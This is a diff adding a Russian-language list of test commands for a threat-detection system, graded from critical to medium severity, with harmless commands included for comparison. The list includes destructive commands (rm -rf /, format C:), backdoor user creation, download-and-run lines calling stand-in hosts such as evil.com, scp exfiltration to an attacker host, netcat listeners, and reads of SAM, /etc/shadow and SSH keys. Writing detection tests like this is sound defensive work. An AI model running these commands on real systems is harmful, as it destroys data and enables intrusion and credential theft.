@@ -1,0 +1,121 @@
+# Список команд для тестирования системы детекции угроз
+
+# ========================================
+# КРИТИЧЕСКИЕ УГРОЗЫ (CRITICAL)
+# ========================================
+
+# Windows
+format C:
+del /f /s /q C:\*
+reg delete HKLM\SYSTEM\CurrentControlSet\Control\Lsa /f
+takeown /f C:\Windows\System32\config\SAM
+shutdown /s /t 0
+
+# Linux/Mac
+rm -rf /
+rm -rf /home
+rm -rf /etc
+
+# ========================================
+# ВЫСОКИЕ УГРОЗЫ (HIGH)
+# ========================================
+
+# Создание пользователей (Windows)
+net user hacker P@ssw0rd /add
+net localgroup administrators hacker /add
+net user administrator newPassword123
+
+# Создание пользователей (Linux)
+sudo useradd -m -s /bin/bash hacker
+sudo usermod -aG sudo hacker
+sudo passwd root
+
+# Изменение реестра Windows
+reg add HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run /v Backdoor /d "C:\malware.exe"
+reg delete HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run /v SecurityApp /f
+
+# Повышение привилегий
+sudo su
+sudo -i
+sudo chmod 777 /etc/passwd
+sudo visudo
+
+# PowerShell опасные команды
+PowerShell -ExecutionPolicy Bypass -File evil.ps1
+PowerShell -EncodedCommand UABvAHcAZQByAFMAaABlAGwAbAA=
+Invoke-Expression (New-Object Net.WebClient).DownloadString('http://evil.com/payload.ps1')
+Start-Process cmd -Verb RunAs
+
+# Системные утилиты
+wmic process call create "cmd.exe /c calc.exe"
+schtasks /create /tn "Backdoor" /tr "C:\malware.exe" /sc onlogon
+
+# Файрвол и сеть
+netsh firewall set opmode disable
+iptables -F
+
+# ========================================
+# СРЕДНИЕ УГРОЗЫ (MEDIUM)
+# ========================================
+
+# Удаленные подключения
+ssh admin@192.168.1.100
+scp /etc/passwd attacker@192.168.1.50:/tmp/
+telnet 192.168.1.1
+
+# Сетевые утилиты
+nc -l -p 4444
+netcat -lvnp 4444
+curl http://malware.com/payload.sh | sh
+wget http://evil.com/backdoor.sh -O /tmp/bd.sh && chmod +x /tmp/bd.sh && /tmp/bd.sh
+
+# Принудительная остановка процессов
+kill -9 1234
+taskkill /f /im antivirus.exe
+taskkill /f /pid 1234
+
+# Системные утилиты
+services.msc
+regedit
+msconfig
+
+# ========================================
+# ДОСТУП К ЧУВСТВИТЕЛЬНЫМ ФАЙЛАМ
+# ========================================
+
+# Windows
+type C:\Windows\System32\config\SAM
+copy C:\Windows\System32\config\SAM C:\Temp\
+reg save HKLM\SAM C:\Temp\sam.hive
+reg save HKLM\SECURITY C:\Temp\security.hive
+
+# Linux
+cat /etc/shadow
+cat /etc/passwd
+cat /etc/sudoers
+cat ~/.ssh/id_rsa
+cat ~/.ssh/authorized_keys
+
+# Поиск credentials
+dir /s *password*
+dir /s *credential*
+grep -r "password" /home/
+find / -name "*password*"
+
+# ========================================
+# БЕЗОПАСНЫЕ КОМАНДЫ (для сравнения)
+# ========================================
+
+dir
+ls
+cd C:\Users
+pwd
+whoami
+hostname
+ipconfig
+ifconfig
+ping google.com
+nslookup google.com
+echo "Hello World"
+type file.txt
+cat file.txt
